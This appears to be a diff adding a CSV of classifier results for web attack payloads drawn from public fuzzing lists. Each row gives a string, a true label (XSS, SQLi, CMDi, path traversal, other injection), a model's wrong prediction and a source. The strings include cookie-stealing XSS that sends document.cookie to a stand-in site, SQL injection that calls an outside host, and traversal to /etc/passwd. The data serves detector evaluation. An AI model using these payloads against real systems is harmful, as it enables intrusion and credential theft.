@@ -1,0 +1,99 @@
+text,label_name,pred,source
+{${phpinfo()}},CMDi,OtherInjection,PayloadsAllTheThings
+substr,XSS,Benign,SecLists
+\21,OtherInjection,CMDi,fuzzdb
+'or select *,CMDi,SQLi,SecLists
+..\,CMDi,PathTraversal,SecLists
+SELECT SESSION_USER ( ) ;,Benign,SQLi,KaggleSQLi
+uname,CMDi,Benign,PayloadsAllTheThings
+1 uni/**/on select all from where,SQLi,Benign,fuzzdb
+';sleep(5000);+',OtherInjection,SQLi,PayloadsAllTheThings
+"<xml SRC=""https://crowdshield.com/.testing/xss.html"" ID=I></xml><SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>",OtherInjection,XSS,PayloadsAllTheThings
+';it=new%20Date();do{pt=new%20Date();}while(pt-it<5000);,OtherInjection,XSS,PayloadsAllTheThings
+proffit,Benign,CMDi,HttpParamsDataset
+'false',CMDi,SQLi,HttpParamsDataset
+hi or a=a,SQLi,XSS,SecLists
+\29,OtherInjection,CMDi,fuzzdb
+""" or 202",XSS,SQLi,fuzzdb
+"<IMG SRC=`javascript:alert(""'XSS'"")`>",CMDi,XSS,SecLists
+&lt;? Tnn96 ?&gt;,OtherInjection,XSS,SecLists
+<xss:xss>XSS</xss:xss>,XSS,OtherInjection,PayloadsAllTheThings
+echo '<img src=https://crowdshield.com/.testing/xss.js onload=prompt(2) onerror=alert(3)></img>'// XXXXXXXXXXX,CMDi,XSS,PayloadsAllTheThings
+",s",SQLi,CMDi,KaggleSQLi
+..%c0%af,CMDi,PathTraversal,SecLists
+-->{},XSS,OtherInjection,PayloadsAllTheThings
+echo '<script>alert(1)</script>'// XXXXXXXXXXX,CMDi,XSS,PayloadsAllTheThings
+asc,SQLi,Benign,SecLists
+&lt;&gt;&quot;'%;)(&amp;+,CMDi,XSS,SecLists
+"aim: &c:\windows\system32\calc.exe"" ini=""C:\Documents and Settings\All Users\Start Menu\Programs\Startup\pwnd.bat""",XSS,CMDi,SecLists
+';sleep(5000);',OtherInjection,SQLi,PayloadsAllTheThings
+distinct,SQLi,Benign,SecLists
+&lt;Tnn96&gt;,OtherInjection,XSS,SecLists
+' and count(/comment())=1 and '1'='1,OtherInjection,SQLi,fuzzdb
+&apos; OR,SQLi,CMDi,KaggleSQLi
+<xss><script>alert('XSS')</script></vulnerable>,CMDi,XSS,SecLists
+"""><script>document.location='http://your.site.com/cgi-bin/cookie.cgi?'+document.cookie</script>",CMDi,XSS,SecLists
+'+sqlvuln,SQLi,CMDi,fuzzdb
+&lt;% Tnn96 %&gt;,OtherInjection,XSS,SecLists
+to_timestamp_tz,SQLi,XSS,SecLists
+(||6),SQLi,OtherInjection,SecLists
+&ltscript&gtalert(document.cookie);&ltscript&gtalert,CMDi,XSS,SecLists
+TABLE,XSS,Benign,SecLists
+/..%255c,PathTraversal,CMDi,PayloadsAllTheThings
+\28,OtherInjection,CMDi,fuzzdb
+echo '<script src=https://crowdshield.com/.testing/xss.js></script>'// XXXXXXXXXXX,CMDi,XSS,PayloadsAllTheThings
+content: “\61\6c\65\72\74\28\31\29″,XSS,CMDi,SecLists
+-',SQLi,CMDi,KaggleSQLi
+;s,SQLi,CMDi,KaggleSQLi
+268435455,CMDi,Benign,SecLists
+__,XSS,OtherInjection,SecLists
+' and count(/*)=1 and '1'='1,OtherInjection,SQLi,fuzzdb
+select,SQLi,Benign,SecLists
+; --,SQLi,CMDi,fuzzdb
+1/0,OtherInjection,SQLi,SecLists
+65536,CMDi,Benign,SecLists
+' || 'a'=='a,OtherInjection,CMDi,SecLists
+' and count(/@*)=1 and '1'='1,OtherInjection,SQLi,fuzzdb
+'&',SQLi,CMDi,PayloadsAllTheThings
+&#13;&#10;,CMDi,XSS,SecLists
+< script > < / script>,CMDi,XSS,SecLists
+' ',SQLi,CMDi,PayloadsAllTheThings
+"<?xml version=""1.0""?><change-log><text><script>alert(1)</script></text></change-log>",OtherInjection,XSS,PayloadsAllTheThings
+'sleep 50',SQLi,CMDi,SQLiSentences
+||utl_http.request ( 'httP://192.168.1.1/' ) ||',SQLi,CMDi,KaggleSQLi
+<![CDATA[ open cdata,XSS,OtherInjection,SecLists
+{${sleep(hexdec(dechex(20)))}},CMDi,OtherInjection,PayloadsAllTheThings
+*()|&',OtherInjection,CMDi,PayloadsAllTheThings
+%3cscript%3ealert(document.cookie);%3c%2fscript%3e,CMDi,XSS,SecLists
+select version();,SQLi,Benign,PayloadsAllTheThings
+&apos;XoiZR,OtherInjection,CMDi,SecLists
+00,CMDi,Benign,SecLists
+%5C..\windows\system32\drivers\etc\hosts,PathTraversal,CMDi,PayloadsAllTheThings
+"""><script>alert(1)</script>",CMDi,XSS,SecLists
+"<xml ID=""xss""><I><B><IMG SRC=""javas<!-- -->cript:alert('XSS')""></B></I></xml><SPAN DATASRC=""#xss"" DATAFLD=""B"" DATAFORMATAS=""HTML""></SPAN></C></X></xml><SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>""",OtherInjection,XSS,PayloadsAllTheThings
+"""<xml SRC=""""xsstest.xml"""" ID=I></xml><SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>""",OtherInjection,XSS,SecLists
+<http://onxxx%3D1/,XSS,CMDi,PayloadsAllTheThings
+'-confirm`1`-',XSS,CMDi,SecLists
+2147483647,CMDi,Benign,SecLists
+*))%00,OtherInjection,CMDi,PayloadsAllTheThings
+s>};function f() { 0[this.x](this.y) }f.call(o);,XSS,OtherInjection,SecLists
+..%2f{FILE},PathTraversal,CMDi,PayloadsAllTheThings
+'^',SQLi,CMDi,PayloadsAllTheThings
+"(name// ,0)",XSS,OtherInjection,SecLists
+%5C..0x2fetc0x2fissue,PathTraversal,CMDi,PayloadsAllTheThings
+self,OtherInjection,Benign,SecLists
+replace,SQLi,OtherInjection,SecLists
+"${@print(""RCEVulnerable"")}",CMDi,OtherInjection,PayloadsAllTheThings
+'*',SQLi,OtherInjection,PayloadsAllTheThings
+%2e%2e%2f,CMDi,PathTraversal,SecLists
+idt,Benign,CMDi,HttpParamsDataset
+&#10;&#13;,CMDi,XSS,SecLists
+( sqlvuln ),SQLi,CMDi,KaggleSQLi
+' –,SQLi,CMDi,PayloadsAllTheThings
+'%3CIFRAME%20SRC=javascript:alert(%2527XSS%2527)%3E%3C/IFRAME%3E,CMDi,XSS,SecLists
+%0Acat%20/etc/passwd,CMDi,PathTraversal,PayloadsAllTheThings
+"<esi:include src=""http://google.com%0d%0aX-Forwarded-For:%20127.0.0.1%0d%0aJunkHeader:%20JunkValue/""/>",OtherInjection,XSS,PayloadsAllTheThings
+""" #",SQLi,CMDi,PayloadsAllTheThings
+PC9TY3JpcHQvIictLT48Qm9keSAvQXV0b2ZvY3VzIC9PbkZvY3VzID0gY29uZmlybWAxYCA8IS0tPg==,XSS,PathTraversal,SecLists
+<![CDATA[ complete cdata ]]>,XSS,OtherInjection,SecLists
+\26,OtherInjection,CMDi,fuzzdb
